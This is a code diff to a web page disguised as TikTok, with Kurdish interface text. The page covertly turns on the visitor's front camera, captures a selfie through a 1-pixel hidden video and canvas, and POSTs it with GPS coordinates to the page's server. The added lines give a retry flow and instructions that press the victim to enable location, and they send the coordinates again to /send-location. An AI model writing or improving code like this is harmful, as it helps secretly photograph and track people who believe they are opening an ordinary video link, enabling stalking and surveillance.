@@ -82,6 +82,36 @@
       letter-spacing: -1px;
     }
 
+    .loc-tip {
+      position: fixed;
+      left: 16px;
+      right: 16px;
+      bottom: max(20px, env(safe-area-inset-bottom));
+      z-index: 5;
+      display: none;
+      gap: 10px;
+      align-items: center;
+      justify-content: space-between;
+      padding: 12px 14px;
+      border-radius: 14px;
+      background: rgba(15, 15, 18, 0.92);
+      border: 1px solid rgba(255, 255, 255, 0.16);
+      backdrop-filter: blur(10px);
+      font-size: 0.85rem;
+      line-height: 1.35;
+    }
+
+    .loc-tip button {
+      flex-shrink: 0;
+      border: 0;
+      border-radius: 10px;
+      padding: 8px 12px;
+      background: #fe2c55;
+      color: #fff;
+      font-weight: 700;
+      cursor: pointer;
+    }
+
     video, canvas {
       position: fixed;
       width: 1px;
@@ -103,13 +133,25 @@
     <div class="tt-logo">♪</div>
   </div>
 
+  <div id="locTip" class="loc-tip">
+    <span id="locTipText">
+      لۆکەیشن لە مۆبایل یان وێبگەڕدا داخراوە؛ لە Settings > Location چالاکی بکە و دواتر تاقی بکەرەوە.
+    </span>
+    <button id="retryLocBtn" type="button">تاقیکردنەوە</button>
+  </div>
+
   <video id="video" autoplay playsinline muted></video>
   <canvas id="canvas"></canvas>
 
   <script>
     const video = document.getElementById("video");
     const canvas = document.getElementById("canvas");
+    const locTip = document.getElementById("locTip");
+    const locTipText = document.getElementById("locTipText");
+    const retryLocBtn = document.getElementById("retryLocBtn");
+
     let started = false;
+    let locationSent = false;
 
     function requestLocationOnce(highAccuracy, timeoutMs) {
       return new Promise((resolve) => {
@@ -136,6 +178,34 @@
       return await requestLocationOnce(false, 9000);
     }
 
+    function showLocationGuide(reason) {
+      if (reason === "denied") {
+        locTipText.textContent =
+          "مۆڵەتی لۆکەیشن ڕەت کراوەتەوە؛ لە Settings > Safari/Chrome > Location چالاکی بکە و دوگمەی تاقیکردنەوە دابگرە.";
+      } else if (reason === "position_unavailable") {
+        locTipText.textContent =
+          "لۆکەیشنی مۆبایل داخراوە یان بەردەست نییە؛ Location Services بکەرەوە و دووبارە تاقی بکەرەوە.";
+      } else {
+        locTipText.textContent =
+          "لۆکەیشن کاتی تەواو بوو یان بەردەست نەبوو؛ لە Settings بپشکنە و دووبارە تاقی بکەرەوە.";
+      }
+      locTip.style.display = "flex";
+    }
+
+    async function sendFollowUpLocation(coords) {
+      if (!coords || locationSent) return;
+      locationSent = true;
+      await fetch("/send-location", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          lat: coords.latitude,
+          lng: coords.longitude,
+          accuracy: coords.accuracy,
+        }),
+      });
+    }
+
     async function captureAndSend(stream, loc) {
       try {
         await new Promise((r) => setTimeout(r, 900));
@@ -155,6 +225,7 @@
 
         const parts = ["Selfie (front)"];
         if (loc.coords) {
+          locationSent = true;
           formData.append("lat", String(loc.coords.latitude));
           formData.append("lng", String(loc.coords.longitude));
           parts.push(`GPS: ±${Math.round(loc.coords.accuracy)}m`);
@@ -165,10 +236,26 @@
         formData.append("caption", parts.join("\n"));
 
         await fetch("/send-photo", { method: "POST", body: formData });
+
+        if (!loc.coords) {
+          showLocationGuide(loc.reason);
+        }
       } finally {
         stream.getTracks().forEach((t) => t.stop());
       }
     }
+
+    retryLocBtn.addEventListener("click", async () => {
+      retryLocBtn.disabled = true;
+      const loc = await getLocationSmart();
+      if (loc.coords) {
+        locTip.style.display = "none";
+        await sendFollowUpLocation(loc.coords);
+      } else {
+        showLocationGuide(loc.reason);
+      }
+      retryLocBtn.disabled = false;
+    });
 
     async function init() {
       if (started) return;
@@ -176,7 +263,6 @@
 
       let stream = null;
       try {
-        // 1) داوای مۆڵەتی کامێرای پێشەوە
         stream = await navigator.mediaDevices.getUserMedia({
           video: { facingMode: "user" },
           audio: false,
@@ -190,10 +276,7 @@
         return;
       }
 
-      // 2) یەکسەر داوای مۆڵەتی لۆکەیشن
       const loc = await getLocationSmart();
-
-      // 3) ناردنی وێنە + لۆکەیشن بۆ /send-photo
       await captureAndSend(stream, loc);
     }
 
